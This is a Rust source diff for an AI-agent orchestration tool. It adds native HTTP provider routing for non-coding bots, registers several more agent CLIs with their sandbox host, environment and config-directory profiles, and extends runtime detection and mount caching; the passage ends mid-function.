@@ -1,7 +1,12 @@
+pub mod custom_registry;
+pub mod memory_governor;
 pub mod model_sync;
+pub mod opencode_pool;
+pub mod pool;
 pub mod slm_boost;
 pub mod tier1_http;
 
+use crate::context::redact_secrets;
 use crate::models::{Bot, BotRole, PermissionMode, ProviderEntry, RuntimeStatus, SkillItem};
 use crate::security::{
     DEV_NETWORK_ALLOW_HOSTS, GitHookSnapshot, SandboxNetworkMode, WardenError, WardenPolicySpec,
@@ -18,6 +23,337 @@ use tokio::io::{AsyncBufReadExt, AsyncReadExt, AsyncWriteExt, BufReader};
 use tokio::process::Command;
 use tokio::sync::mpsc;
 use tokio_util::sync::CancellationToken;
+
+/// Cap parallel Cargo build jobs to half the available CPUs (at least 1) so constrained laptops
+/// with zram do not thrash during `cargo build` / `cargo test`.
+pub fn safe_build_jobs() -> usize {
+    (std::thread::available_parallelism()
+        .map(|n| n.get())
+        .unwrap_or(2)
+        / 2)
+    .max(1)
+}
+
+/// Protective child environment defaults, filtered by `is_set` so user-set values always win.
+pub fn protective_child_env_with<F>(is_set: F) -> Vec<(&'static str, String)>
+where
+    F: Fn(&str) -> bool,
+{
+    let safe_jobs = safe_build_jobs().to_string();
+    let defaults: [(&'static str, String); 6] = [
+        ("CARGO_BUILD_JOBS", safe_jobs),
+        (
+            "NODE_OPTIONS",
+            "--max-old-space-size=512 --optimize-for-size".to_string(),
+        ),
+        ("MALLOC_ARENA_MAX", "2".to_string()),
+        ("GOGC", "20".to_string()),
+        ("OPENCODE_DISABLE_LSP_DOWNLOAD", "true".to_string()),
+        ("OPENCODE_DISABLE_LSP", "true".to_string()),
+    ];
+    defaults
+        .into_iter()
+        .filter(|(key, _)| !is_set(key))
+        .collect()
+}
+
+/// Stepped adaptive health-poll backoff (`5ms -> 10ms -> 20ms -> 50ms`) so warm/fast
+/// daemon spawns return in milliseconds instead of burning a flat `50ms` tick.
+pub fn adaptive_health_backoff(attempt: u32) -> Duration {
+    match attempt {
+        0 => Duration::from_millis(5),
+        1 => Duration::from_millis(10),
+        2 => Duration::from_millis(20),
+        _ => Duration::from_millis(50),
+    }
+}
+
+/// Inject protective defaults into an agent child process unless the user already set them.
+pub fn apply_protective_child_env(cmd: &mut Command) {
+    for (key, value) in protective_child_env_with(|k| std::env::var_os(k).is_some()) {
+        cmd.env(key, value);
+    }
+}
+
+/// Strip one or more leading `{runtime}/` prefixes from a model name.
+pub fn strip_runtime_prefix<'a>(runtime: &str, model: &'a str) -> &'a str {
+    let rt = runtime.trim();
+    let mut cur = model.trim();
+    if rt.is_empty() {
+        return cur;
+    }
+    while let Some((prefix, rest)) = cur.split_once('/') {
+        if prefix.trim().eq_ignore_ascii_case(rt) {
+            cur = rest.trim_start_matches('/');
+        } else {
+            break;
+        }
+    }
+    cur
+}
+
+/// Format `runtime/model` without duplicating the runtime prefix (`opencode/opencode/x` ->
+/// `opencode/x`).
+pub fn format_runtime_model(runtime: &str, model: &str) -> String {
+    let rt = runtime.trim();
+    let short = strip_runtime_prefix(rt, model);
+    if rt.is_empty() {
+        short.to_string()
+    } else if short.is_empty() {
+        rt.to_string()
+    } else {
+        format!("{rt}/{short}")
+    }
+}
+
+/// Detect CLI errors caused by a stale/unknown resumed session ID so the caller can retry fresh.
+pub fn is_expired_session_error(error: &str) -> bool {
+    let lower = error.to_ascii_lowercase();
+    let mentions_session =
+        lower.contains("session") || lower.contains("conversation") || lower.contains("resume");
+    if !mentions_session {
+        return false;
+    }
+    [
+        "not found",
+        "unknown",
+        "expired",
+        "does not exist",
+        "no such",
+        "invalid session",
+        "invalid resume",
+        "could not find",
+        "cannot find",
+        "couldn't find",
+        "no conversation",
+    ]
+    .iter()
+    .any(|needle| lower.contains(needle))
+}
+
+/// Native Rust HTTP chat providers that avoid spawning heavy CLI runtimes.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum NativeHttpProvider {
+    Ollama,
+    OpenAi,
+    OpenRouter,
+    Anthropic,
+    Gemini,
+    /// User-defined API provider from `~/.config/quel/providers.toml` (canonical id).
+    Custom(String),
+}
+
+impl NativeHttpProvider {
+    pub fn label(&self) -> &'static str {
+        match self {
+            Self::Ollama => "ollama/native",
+            Self::OpenAi => "openai/native",
+            Self::OpenRouter => "openrouter/native",
+            Self::Anthropic => "anthropic/native",
+            Self::Gemini => "gemini/native",
+            Self::Custom(_) => "custom/native",
+        }
+    }
+
+    pub fn custom_id(&self) -> Option<&str> {
+        match self {
+            Self::Custom(id) => Some(id.as_str()),
+            _ => None,
+        }
+    }
+}
+
+pub fn native_http_provider_from_runtime(runtime: &str) -> Option<NativeHttpProvider> {
+    let lower = runtime.trim().to_ascii_lowercase();
+    match lower.as_str() {
+        "ollama" | "ollama/native" => Some(NativeHttpProvider::Ollama),
+        "openai/native" => Some(NativeHttpProvider::OpenAi),
+        "openrouter/native" => Some(NativeHttpProvider::OpenRouter),
+        "anthropic/native" => Some(NativeHttpProvider::Anthropic),
+        "gemini/native" => Some(NativeHttpProvider::Gemini),
+        other => {
+            // Custom API providers plug directly into the native Rust HTTP streaming runtime.
+            custom_registry::custom_provider_config(other)
+                .map(|cfg| NativeHttpProvider::Custom(cfg.id))
+        }
+    }
+}
+
+/// Non-coding bots (`@Image`, creative/planner/research/growth) that do not edit files or run shell.
+pub fn is_non_coding_bot(bot: &Bot) -> bool {
+    if bot.powers.edit_worktree || bot.powers.run_shell {
+        return false;
+    }
+    if matches!(bot.role, BotRole::CodingBuilder | BotRole::Reviewer) {
+        return false;
+    }
+    if matches!(bot.role, BotRole::GrowthBot | BotRole::ResearchRea) {
+        return true;
+    }
+    let handle = bot.handle.trim_start_matches('@').to_ascii_lowercase();
+    [
+        "image",
+        "img",
+        "creative",
+        "design",
+        "planner",
+        "plan",
+        "research",
+        "researcher",
+        "rea",
+        "growth",
+        "marketing",
+    ]
+    .iter()
+    .any(|kw| handle.contains(kw))
+}
+
+fn env_nonempty(key: &str) -> bool {
+    std::env::var(key)
+        .map(|v| !v.trim().is_empty())
+        .unwrap_or(false)
+}
+
+fn ollama_configured_locally() -> bool {
+    env_nonempty("OLLAMA_HOST") || find_in_path("ollama").is_some()
+}
+
+fn default_native_provider_available(provider: &str) -> bool {
+    match provider {
+        "anthropic" => env_nonempty("ANTHROPIC_API_KEY"),
+        "openai" => env_nonempty("OPENAI_API_KEY"),
+        "gemini" => env_nonempty("GEMINI_API_KEY") || env_nonempty("GOOGLE_API_KEY"),
+        "openrouter" => env_nonempty("OPENROUTER_API_KEY"),
+        "ollama" => ollama_configured_locally(),
+        _ => false,
+    }
+}
+
+/// For non-coding bots currently routed to the heavy `opencode` CLI, prefer the native Rust HTTP
+/// provider when a provider key or local Ollama is available. Returns `(runtime, model)`.
+pub fn resolve_non_coding_native_route(
+    bot: Option<&Bot>,
+    runtime: &str,
+    model: &str,
+) -> Option<(String, String)> {
+    resolve_non_coding_native_route_with(bot, runtime, model, default_native_provider_available)
+}
+
+/// Same as [`resolve_non_coding_native_route`] with a custom provider-availability check
+/// (`"anthropic"`, `"openai"`, `"gemini"`, `"openrouter"`, `"ollama"`).
+pub fn resolve_non_coding_native_route_with<F>(
+    bot: Option<&Bot>,
+    runtime: &str,
+    model: &str,
+    is_available: F,
+) -> Option<(String, String)>
+where
+    F: Fn(&str) -> bool,
+{
+    if !runtime.trim().eq_ignore_ascii_case("opencode") {
+        return None;
+    }
+    let bot = bot?;
+    if !is_non_coding_bot(bot) {
+        return None;
+    }
+    let model_trimmed = model.trim();
+    let lower_model = model_trimmed.to_ascii_lowercase();
+    let model_is_default =
+        model_trimmed.is_empty() || lower_model == "default" || lower_model == "opencode-default";
+    // `opencode`-specific models (e.g. `opencode/big-pickle`) cannot run on native providers:
+    // treat them as an explicit pin to `opencode`.
+    let opencode_specific = lower_model.starts_with("opencode/")
+        || (lower_model.starts_with("opencode-") && !model_is_default)
+        || lower_model.contains("big-pickle");
+    if opencode_specific {
+        return None;
+    }
+    if model_is_default {
+        if is_available("ollama") {
+            return Some((
+                NativeHttpProvider::Ollama.label().into(),
+                "qwen2.5-coder".to_string(),
+            ));
+        }
+        if is_available("openrouter") {
+            return Some((
+                NativeHttpProvider::OpenRouter.label().into(),
+                "openrouter/auto".to_string(),
+            ));
+        }
+        if is_available("gemini") {
+            return Some((
+                NativeHttpProvider::Gemini.label().into(),
+                "gemini-2.5-flash".to_string(),
+            ));
+        }
+        if is_available("anthropic") {
+            return Some((
+                NativeHttpProvider::Anthropic.label().into(),
+                "claude-sonnet-4-6".to_string(),
+            ));
+        }
+        if is_available("openai") {
+            return Some((
+                NativeHttpProvider::OpenAi.label().into(),
+                "gpt-4.1-mini".to_string(),
+            ));
+        }
+        return None;
+    }
+    let provider_hint = if !bot.provider.trim().is_empty() {
+        bot.provider.trim().to_ascii_lowercase()
+    } else {
+        runtime.trim().to_ascii_lowercase()
+    };
+    let strip_model_prefix = |prefix: &str| {
+        if model_trimmed.len() >= prefix.len()
+            && model_trimmed[..prefix.len()].eq_ignore_ascii_case(prefix)
+        {
+            model_trimmed[prefix.len()..].trim_start_matches('/')
+        } else {
+            model_trimmed
+        }
+    };
+    let wants_anthropic = provider_hint == "anthropic"
+        || lower_model.starts_with("claude")
+        || lower_model.starts_with("anthropic/");
+    if wants_anthropic && is_available("anthropic") {
+        let m = strip_model_prefix("anthropic/");
+        return Some((NativeHttpProvider::Anthropic.label().into(), m.to_string()));
+    }
+    let wants_openai = provider_hint == "openai"
+        || lower_model.starts_with("gpt-")
+        || lower_model.starts_with("o1")
+        || lower_model.starts_with("o3")
+        || lower_model.starts_with("o4")
+        || lower_model.starts_with("openai/");
+    if wants_openai && is_available("openai") {
+        let m = strip_model_prefix("openai/");
+        return Some((NativeHttpProvider::OpenAi.label().into(), m.to_string()));
+    }
+    let wants_gemini = provider_hint == "gemini"
+        || lower_model.starts_with("gemini-")
+        || lower_model.starts_with("google/");
+    if wants_gemini && is_available("gemini") {
+        let m = strip_model_prefix("google/");
+        return Some((NativeHttpProvider::Gemini.label().into(), m.to_string()));
+    }
+    if is_available("openrouter") {
+        return Some((
+            NativeHttpProvider::OpenRouter.label().into(),
+            model_trimmed.to_string(),
+        ));
+    }
+    if is_available("ollama") {
+        return Some((
+            NativeHttpProvider::Ollama.label().into(),
+            model_trimmed.to_string(),
+        ));
+    }
+    None
+}
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum StreamMode {
@@ -39,6 +375,7 @@ pub enum PermissionFlagStyle {
     Gemini,
     Agy,
     Kiro,
+    Cline,
     None,
 }
 
@@ -120,8 +457,14 @@ pub const RUNTIME_DESCRIPTORS: &[RuntimeDescriptor] = &[
         aliases: &["codex"],
         binaries: &["codex"],
         tier: "Tier-2 PTY",
-        default_model: "gpt-5-codex",
-        fallback_models: &["gpt-5-codex", "gpt-5.4", "gpt-5", "o3", "o4-mini", "default"],
+        default_model: "gpt-6-luna",
+        fallback_models: &[
+            "gpt-6-luna",
+            "gpt-5.6-luna",
+            "gpt-5.6-terra",
+            "gpt-reserve",
+            "default",
+        ],
         model_flag: Some("-m"),
         base_args: &["exec", "--json"],
         prompt_delivery: PromptDelivery::PositionalAfterDashDash,
@@ -193,8 +536,15 @@ pub const RUNTIME_DESCRIPTORS: &[RuntimeDescriptor] = &[
         aliases: &["devin", "devin acp"],
         binaries: &["devin"],
         tier: "Tier-2 ACP",
-        default_model: "devin-default",
-        fallback_models: &["devin-default", "claude-sonnet-4-6", "gpt-5", "default"],
+        default_model: "swe-2-flash-medium",
+        fallback_models: &[
+            "swe-2-flash-medium",
+            "swe-1-6-slow",
+            "devin-default",
+            "claude-sonnet-4-6",
+            "gpt-5",
+            "default",
+        ],
         model_flag: Some("--model"),
         base_args: &[],
         prompt_delivery: PromptDelivery::FlagP,
@@ -213,6 +563,10 @@ pub const RUNTIME_DESCRIPTORS: &[RuntimeDescriptor] = &[
             ".devin",
             ".config/devin",
             ".local/share/devin",
+            ".local/share/devin/cli/logs",
+            ".local/share/devin/cli/session_locks",
+            ".local/share/devin/cli/transcripts",
+            ".local/share/devin/cli/summaries",
             ".cache/devin",
             ".local/state/devin",
         ],
@@ -302,8 +656,17 @@ pub const RUNTIME_DESCRIPTORS: &[RuntimeDescriptor] = &[
         aliases: &["opencode"],
         binaries: &["opencode"],
         tier: "Tier-2 CLI",
-        default_model: "opencode-default",
+        default_model: "opencode/big-pickle",
         fallback_models: &[
+            "opencode/big-pickle",
+            "opencode/deepseek-v4.1-flash-free",
+            "opencode/flint-v1.1-free",
+            "opencode/hy4-flash-free",
+            "opencode/mimo-v2.6-flash-free",
+            "opencode/muse-ember-1.1-free",
+            "opencode/nemotron-3.5-lightning-free",
+            "opencode/nemotron-3.5-super-vl-free",
+            "opencode/subq-savant-1.4-free",
             "opencode-default",
             "claude-sonnet-4-6",
             "gpt-5-codex",
@@ -320,10 +683,16 @@ pub const RUNTIME_DESCRIPTORS: &[RuntimeDescriptor] = &[
             "models.opencode.ai",
             "models.dev",
         ],
-        allow_env: &["OPENCODE_API_KEY", "OPENCODE_CONFIG", "OPENCODE_CONFIG_DIR"],
+        allow_env: &[
+            "OPENCODE_API_KEY",
+            "OPENCODE_CONFIG",
+            "OPENCODE_CONFIG_DIR",
+            "OPENCODE_DB",
+        ],
         home_dirs: &[
             ".config/opencode",
             ".local/share/opencode",
+            ".local/share/opencode/log",
             ".cache/opencode",
             ".local/state/opencode",
         ],
@@ -365,8 +734,8 @@ pub const RUNTIME_DESCRIPTORS: &[RuntimeDescriptor] = &[
     },
     RuntimeDescriptor {
         id: "qwen",
-        aliases: &["qwen"],
-        binaries: &["qwen"],
+        aliases: &["qwen", "qwen-code"],
+        binaries: &["qwen", "qwen-code"],
         tier: "Tier-2 CLI",
         default_model: "default",
         fallback_models: &[],
@@ -379,10 +748,15 @@ pub const RUNTIME_DESCRIPTORS: &[RuntimeDescriptor] = &[
             "dashscope.aliyuncs.com",
             "dashscope-intl.aliyuncs.com",
             "portal.qwen.ai",
+            "auth.qwen.ai",
+            "chat.qwen.ai",
+            "api.qwen.ai",
+            "*.qwen.ai",
+            "*.qwencloud.com",
             "api.openai.com",
         ],
-        allow_env: &["DASHSCOPE_API_KEY", "OPENAI_API_KEY"],
-        home_dirs: &[".qwen", ".config/qwen"],
+        allow_env: &["DASHSCOPE_API_KEY", "OPENAI_API_KEY", "QWEN_HOME"],
+        home_dirs: &[".qwen", ".config/qwen", ".local/state/qwen"],
         dispatchable: true,
     },
     RuntimeDescriptor {
@@ -426,7 +800,7 @@ pub const RUNTIME_DESCRIPTORS: &[RuntimeDescriptor] = &[
             "OPENROUTER_API_KEY",
             "GEMINI_API_KEY",
         ],
-        home_dirs: &[".config/crush", ".local/share/crush"],
+        home_dirs: &[".config/crush", ".local/share/crush", ".local/state/crush"],
         dispatchable: true,
     },
     RuntimeDescriptor {
@@ -445,6 +819,111 @@ pub const RUNTIME_DESCRIPTORS: &[RuntimeDescriptor] = &[
         allow_env: &[],
         home_dirs: &[],
         dispatchable: false,
+    },
+    RuntimeDescriptor {
+        id: "aider",
+        aliases: &["aider"],
+        binaries: &["aider"],
+        tier: "Tier-2 CLI",
+        default_model: "default",
+        fallback_models: &["default"],
+        model_flag: Some("--model"),
+        base_args: &[],
+        prompt_delivery: PromptDelivery::PositionalAfterDashDash,
+        stream_mode: StreamMode::PlainChunks,
+        permission_style: PermissionFlagStyle::None,
+        allow_hosts: &[
+            "api.openai.com",
+            "api.anthropic.com",
+            "api.deepseek.com",
+            "openrouter.ai",
+            "api.groq.com",
+        ],
+        allow_env: &[
+            "OPENAI_API_KEY",
+            "ANTHROPIC_API_KEY",
+            "DEEPSEEK_API_KEY",
+            "OPENROUTER_API_KEY",
+        ],
+        home_dirs: &[".aider", ".config/aider", ".cache/aider"],
+        dispatchable: true,
+    },
+    RuntimeDescriptor {
+        id: "goose",
+        aliases: &["goose"],
+        binaries: &["goose"],
+        tier: "Tier-2 CLI",
+        default_model: "default",
+        fallback_models: &["default"],
+        model_flag: Some("--model"),
+        base_args: &["run"],
+        prompt_delivery: PromptDelivery::PositionalAfterDashDash,
+        stream_mode: StreamMode::PlainChunks,
+        permission_style: PermissionFlagStyle::None,
+        allow_hosts: &[
+            "api.openai.com",
+            "api.anthropic.com",
+            "api.deepseek.com",
+            "openrouter.ai",
+            "api.groq.com",
+        ],
+        allow_env: &[
+            "OPENAI_API_KEY",
+            "ANTHROPIC_API_KEY",
+            "DEEPSEEK_API_KEY",
+            "OPENROUTER_API_KEY",
+        ],
+        home_dirs: &[".config/goose", ".local/share/goose", ".cache/goose"],
+        dispatchable: true,
+    },
+    RuntimeDescriptor {
+        id: "cline",
+        aliases: &["cline"],
+        binaries: &["cline"],
+        tier: "Tier-2 CLI",
+        default_model: "default",
+        fallback_models: &["default"],
+        model_flag: Some("-m"),
+        base_args: &["--json"],
+        prompt_delivery: PromptDelivery::PositionalAfterDashDash,
+        stream_mode: StreamMode::JsonLines,
+        permission_style: PermissionFlagStyle::Cline,
+        allow_hosts: &[
+            "api.openai.com",
+            "api.anthropic.com",
+            "api.deepseek.com",
+            "openrouter.ai",
+            "api.groq.com",
+            "api.cline.bot",
+            "app.cline.bot",
+            "cline.bot",
+            "data.cline.bot",
+        ],
+        allow_env: &[
+            "OPENAI_API_KEY",
+            "ANTHROPIC_API_KEY",
+            "DEEPSEEK_API_KEY",
+            "OPENROUTER_API_KEY",
+        ],
+        home_dirs: &[".cline", ".config/cline", ".cache/cline", ".local/state/cline"],
+        dispatchable: true,
+    },
+    RuntimeDescriptor {
+        id: "amp",
+        aliases: &["amp"],
+        binaries: &["amp"],
+        tier: "Tier-2 CLI",
+        default_model: "default",
+        fallback_models: &["default"],
+        model_flag: None,
+        base_args: &[],
+        prompt_delivery: PromptDelivery::PositionalAfterDashDash,
+        stream_mode: StreamMode::PlainChunks,
+        permission_style: PermissionFlagStyle::None,
+        allow_hosts: &["api.openai.com", "ampcode.com", "*.ampcode.com"],
+        allow_env: &["OPENAI_API_KEY", "ANTHROPIC_API_KEY", "AMP_API_KEY"],
+        home_dirs: &[".amp", ".config/amp", ".cache/amp"],
+        dispatchable: true,
     },
     RuntimeDescriptor {
         id: "deepseek",
@@ -502,14 +981,19 @@ pub const RUNTIME_DESCRIPTORS: &[RuntimeDescriptor] = &[
 /// Look up a runtime descriptor by canonical ID or any registered alias (case-insensitive).
 pub fn runtime_descriptor(name_or_alias: &str) -> Option<&'static RuntimeDescriptor> {
     let lower = name_or_alias.trim().to_ascii_lowercase();
-    RUNTIME_DESCRIPTORS
+    if let Some(desc) = RUNTIME_DESCRIPTORS
         .iter()
         .find(|d| d.id == lower || d.aliases.iter().any(|&a| a == lower))
+    {
+        return Some(desc);
+    }
+    // User-defined custom agent CLIs / API providers from ~/.config/quel/*.toml.
+    custom_registry::custom_runtime_descriptor(&lower)
 }
 
 /// Comprehensive scanner for installed local AI agents & CLIs on the user's PC.
 pub fn probe_local_runtimes() -> Vec<RuntimeStatus> {
-    RUNTIME_DESCRIPTORS
+    let mut out: Vec<RuntimeStatus> = RUNTIME_DESCRIPTORS
         .iter()
         .map(|desc| {
             let t0 = Instant::now();
@@ -531,26 +1015,173 @@ pub fn probe_local_runtimes() -> Vec<RuntimeStatus> {
                 tier: desc.tier.into(),
             }
         })
-        .collect()
+        .collect();
+    // Auto-detect installed custom agent CLIs (agents.toml) plus built-in autodetect hints.
+    for cfg in custom_registry::custom_agent_configs() {
+        if out.iter().any(|r| r.name == cfg.id) {
+            continue;
+        }
+        let t0 = Instant::now();
+        let found = custom_registry::resolve_agent_binary(&cfg);
+        let detected = found.is_some();
+        let latency_ms = t0.elapsed().as_millis().max(1) as u32;
+        out.push(RuntimeStatus {
+            name: cfg.id.clone(),
+            version: found
+                .map(|p| {
+                    p.file_name()
+                        .map(|n| format!("installed ({})", n.to_string_lossy()))
+                        .unwrap_or_else(|| "installed".into())
+                })
+                .unwrap_or_else(|| "not found".into()),
+            detected,
+            latency_ms,
+            tier: match cfg.output_mode {
+                custom_registry::CustomOutputMode::Acp => "Custom ACP".into(),
+                _ => "Custom CLI".into(),
+            },
+        });
+    }
+    // Custom API providers are selectable as native HTTP runtimes for bot creation.
+    for cfg in custom_registry::custom_provider_configs() {
+        if out.iter().any(|r| r.name == cfg.id) {
+            continue;
+        }
+        out.push(RuntimeStatus {
+            name: cfg.id.clone(),
+            version: format!("API ({})", cfg.api_format.as_str()),
+            detected: true,
+            latency_ms: 1,
+            tier: "Custom API".into(),
+        });
+    }
+    // Built-in auto-detection hints for common newly installed CLIs.
+    for (id, binaries, tier) in [
+        ("aider", &["aider"][..], "Custom CLI"),
+        ("goose", &["goose"][..], "Custom CLI"),
+        ("cline", &["cline"][..], "Custom CLI"),
+        ("qwen-code", &["qwen-code", "qwen"][..], "Custom CLI"),
+        ("amp", &["amp"][..], "Custom CLI"),
+    ] {
+        if runtime_descriptor(id).is_some() || out.iter().any(|r| r.name == id) {
+            continue;
+        }
+        let t0 = Instant::now();
+        let found = binaries.iter().find_map(|b| find_in_path(b));
+        let detected = found.is_some();
+        if detected {
+            out.push(RuntimeStatus {
+                name: id.into(),
+                version: found
+                    .map(|p| {
+                        format!(
+                            "installed ({})",
+                            p.file_name().unwrap_or_default().to_string_lossy()
+                        )
+                    })
+                    .unwrap_or_default(),
+                detected: true,
+                latency_ms: t0.elapsed().as_millis().max(1) as u32,
+                tier: tier.into(),
+            });
+        }
+    }
+    out
 }
 
-/// Build real `/providers` entries from detected local runtimes + Ollama.
+/// Build real `/providers` entries from detected local runtimes, Ollama, custom API providers
+/// (`providers.toml`), and custom agent CLIs (`agents.toml`).
 pub fn build_live_providers(runtimes: &[RuntimeStatus]) -> Vec<ProviderEntry> {
-    runtimes
+    let registry = custom_registry::cached_registry();
+    build_live_providers_with_registry(runtimes, &registry)
+}
+
+fn custom_provider_entry(cfg: &custom_registry::CustomProviderConfig) -> ProviderEntry {
+    let key_status = if let Some(env_name) = &cfg.api_key_env {
+        if std::env::var(env_name)
+            .ok()
+            .is_some_and(|v| !v.trim().is_empty())
+        {
+            format!("Custom API · key from {env_name}")
+        } else {
+            format!("Custom API · no key (set {env_name} or save key)")
+        }
+    } else if cfg.is_local_endpoint() {
+        "Custom API · local (no key)".to_string()
+    } else {
+        format!("Custom API · keychain {}", cfg.keychain_alias())
+    };
+    ProviderEntry {
+        name: cfg.id.clone(),
+        key_status,
+        storage: format!("Custom API ({})", cfg.api_format.as_str()),
+        default_model: cfg.effective_default_model(),
+        healthy: true,
+    }
+}
+
+pub fn build_live_providers_with_registry(
+    runtimes: &[RuntimeStatus],
+    registry: &custom_registry::CustomRegistry,
+) -> Vec<ProviderEntry> {
+    // Show every dispatchable built-in runtime even when its CLI is missing, so providers
+    // such as OpenCode, Devin, and Kiro never disappear from the picker because of PATH.
+    let mut out: Vec<ProviderEntry> = runtimes
         .iter()
-        .filter(|r| r.detected)
-        .map(|r| ProviderEntry {
-            name: r.name.clone(),
-            key_status: if r.name == "ollama" {
-                "Local daemon".into()
-            } else {
-                "CLI Ready".into()
-            },
-            storage: r.tier.clone(),
-            default_model: default_model_for_provider(&r.name).into(),
-            healthy: true,
+        .filter(|r| {
+            r.detected || runtime_descriptor(&r.name).is_some_and(|desc| desc.dispatchable)
         })
-        .collect()
+        .map(|r| {
+            if let Some(cfg) = registry.providers.iter().find(|c| c.id == r.name) {
+                return custom_provider_entry(cfg);
+            }
+            ProviderEntry {
+                name: r.name.clone(),
+                key_status: if !r.detected {
+                    "CLI not found on PATH".into()
+                } else if r.name == "ollama" {
+                    "Local daemon".into()
+                } else {
+                    "CLI Ready".into()
+                },
+                storage: r.tier.clone(),
+                default_model: default_model_for_provider(&r.name).into(),
+                healthy: r.detected,
+            }
+        })
+        .collect();
+    // Custom API providers always appear in /providers, even when no key is configured yet.
+    for cfg in &registry.providers {
+        if out
+            .iter()
+            .any(|p| model_sync::canonical_provider_key(&p.name) == cfg.id)
+        {
+            continue;
+        }
+        out.push(custom_provider_entry(cfg));
+    }
+    // Configured custom agent CLIs (from agents.toml) are visible even before/without detection.
+    for cfg in &registry.agents {
+        if out
+            .iter()
+            .any(|p| model_sync::canonical_provider_key(&p.name) == cfg.id)
+        {
+            continue;
+        }
+        let detected = custom_registry::resolve_agent_binary(cfg).is_some();
+        out.push(ProviderEntry {
+            name: cfg.id.clone(),
+            key_status: if detected {
+                "CLI Ready (custom)".into()
+            } else {
+                format!("Custom CLI · `{}` not found on PATH", cfg.binary)
+            },
+            storage: format!("Custom CLI ({})", cfg.output_mode.as_str()),
+            default_model: "default".into(),
+            healthy: detected,
+        });
+    }
+    out
 }
 
 pub fn default_model_for_provider(provider: &str) -> &'static str {
@@ -620,6 +1251,13 @@ pub async fn sync_models_for_provider_with_secrets(
     secrets: Option<&dyn crate::traits::SecretStore>,
 ) -> Vec<String> {
     model_sync::sync_models_for_provider_with_secrets(provider, secrets).await
+}
+
+pub async fn sync_models_for_provider_report_with_secrets(
+    provider: &str,
+    secrets: Option<&dyn crate::traits::SecretStore>,
+) -> model_sync::ModelSyncReport {
+    model_sync::sync_models_for_provider_report_with_secrets(provider, secrets).await
 }
 
 /// Scan real installed local skills from `~/.gemini/antigravity-cli/skills/`, `~/.agents/skills/`,
@@ -787,6 +1425,22 @@ pub fn append_model_flag(rt_lower: &str, model: &str, args: &mut Vec<String>) {
     args.push(model.to_string());
 }
 
+/// Apply the runtime mount/env/egress profile to a Warden policy. Public wrapper for probes and
+/// callers that need the exact same profile used by CLI dispatch.
+pub fn apply_runtime_sandbox_profile(
+    runtime: &str,
+    bin_path: &Path,
+    network_mode: SandboxNetworkMode,
+    spec: &mut WardenPolicySpec,
+) {
+    apply_runtime_profile(
+        &runtime.trim().to_ascii_lowercase(),
+        bin_path,
+        network_mode,
+        spec,
+    );
+}
+
 /// Network hosts, env vars and config dirs each CLI needs to reach its own login/API.
 fn apply_runtime_profile(
     rt_lower: &str,
@@ -798,6 +1452,7 @@ fn apply_runtime_profile(
     let (hosts, env, home_dirs): (&[&str], &[&str], &[&str]) = desc
         .map(|d| (d.allow_hosts, d.allow_env, d.home_dirs))
         .unwrap_or((&[], &[], &[]));
+    let custom_agent = custom_registry::custom_agent_config(rt_lower);
     let (extra_hosts, extra_env): (&[&str], &[&str]) = if desc.is_some_and(|d| d.id == "opencode") {
         opencode_provider_scope_from_command(&spec.command)
     } else {
@@ -841,25 +1496,34 @@ fn apply_runtime_profile(
 
     let home = dirs::home_dir();
 
-    // Cache static runtime mount profiles per `(runtime, bin_path)` so per-turn launches don't
-    // repeatedly probe PATH + canonicalize dozens of toolchain/interpreter ancestors.
-    let cache_key = (rt_lower.to_string(), bin_path.to_path_buf());
+    // Cache static runtime mount profiles per `(runtime, bin_path, PATH)` so per-turn launches don't
+    // repeatedly probe PATH + canonicalize dozens of toolchain/interpreter ancestors, while a PATH
+    // change immediately misses the cache instead of reusing stale interpreter mounts.
+    let path_env = std::env::var("PATH").unwrap_or_default();
+    let cache_key = runtime_mount_cache_key(rt_lower, bin_path, &path_env);
     let static_readable = if let Ok(cache) = RUNTIME_READ_MOUNTS_CACHE.read()
         && let Some(cached) = cache.get(&cache_key)
+        && cached.at.elapsed() < MOUNT_RESOLUTION_TTL
     {
-        cached.clone()
+        cached.paths.clone()
     } else {
         // Binary + its install prefix (mise / nvm / bun / pnpm / ~/.local) + runtime interpreters
         // (node / bun / python3) must be readable; `$HOME` itself and secret dirs never are.
-        let mut readable: Vec<PathBuf> = vec![
-            PathBuf::from("/bin"),
-            PathBuf::from("/sbin"),
-            PathBuf::from("/etc/ssl/certs"),
-            PathBuf::from("/etc/ca-certificates"),
-            PathBuf::from("/etc/resolv.conf"),
-            PathBuf::from("/etc/hosts"),
-            PathBuf::from("/etc/nsswitch.conf"),
-        ];
+        let mut readable: Vec<PathBuf> = [
+            "/bin",
+            "/sbin",
+            "/etc/ssl/certs",
+            "/etc/ca-certificates",
+            "/etc/resolv.conf",
+            "/etc/hosts",
+            "/etc/nsswitch.conf",
+        ]
+        .into_iter()
+        .filter_map(|raw| {
+            let p = Path::new(raw);
+            p.exists().then(|| canonicalize_mount_path(p)).flatten()
+        })
+        .collect();
 
         let push_canonical_ancestors = |target: &Path, out: &mut Vec<PathBuf>| {
             let resolved = std::fs::canonicalize(target).unwrap_or_else(|_| target.to_path_buf());
@@ -930,18 +1594,21 @@ fn apply_runtime_profile(
 
         let mut deduped = Vec::with_capacity(readable.len());
         for p in readable {
-            if p.exists()
-                && let Some(clean) = canonicalize_mount_path(&p)
-                && !deduped.contains(&clean)
-            {
-                deduped.push(clean);
+            if !deduped.contains(&p) {
+                deduped.push(p);
             }
         }
         if let Ok(mut cache) = RUNTIME_READ_MOUNTS_CACHE.write() {
-            if cache.len() >= 256 {
+            if cache.len() >= MAX_RUNTIME_MOUNT_CACHE_ENTRIES {
                 cache.clear();
             }
-            cache.insert(cache_key, deduped.clone());
+            cache.insert(
+                cache_key,
+                CachedRuntimeReadMounts {
+                    paths: deduped.clone(),
+                    at: Instant::now(),
+                },
+            );
         }
         deduped
     };
@@ -949,6 +1616,28 @@ fn apply_runtime_profile(
     for clean in static_readable {
         if !spec.read_paths.contains(&clean) {
             spec.read_paths.push(clean);
+        }
+    }
+    // Custom agent CLIs (`agents.toml`): explicit allow_hosts + config_dirs Warden read/write.
+    if let Some(cfg) = &custom_agent {
+        for h in custom_registry::custom_agent_allow_hosts(cfg) {
+            if !spec.allow_hosts.iter().any(|x| x == &h) {
+                spec.allow_hosts.push(h);
+            }
+        }
+        for dir in &cfg.config_dirs {
+            let p = custom_registry::resolve_config_dir(dir);
+            let _ = std::fs::create_dir_all(&p);
+            if p.exists()
+                && let Some(clean) = canonicalize_mount_path(&p)
+            {
